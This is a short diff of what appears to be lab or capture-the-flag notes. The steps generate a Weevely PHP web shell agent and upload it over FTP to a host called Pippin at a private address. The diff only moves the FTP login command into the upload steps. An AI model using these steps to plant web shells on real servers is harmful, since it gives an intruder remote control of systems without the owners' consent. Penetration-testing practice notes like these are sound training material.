@@ -1,11 +1,8 @@
-## FTP to Pippin:
-* `ftp -i 10.0.5.25`
-
 ## Generate PHP Agent With Weevely:
 * `weevely generate PASSWORD ~/chief.php`
 
 ## Upload the Agent to Pippin:
-* Log into pippin using ftp
+* Log into pippin using ftp: `ftp -i 10.0.5.25`
 * Change to the `upload` directory
 * Upload the file: `put chief.php`
 
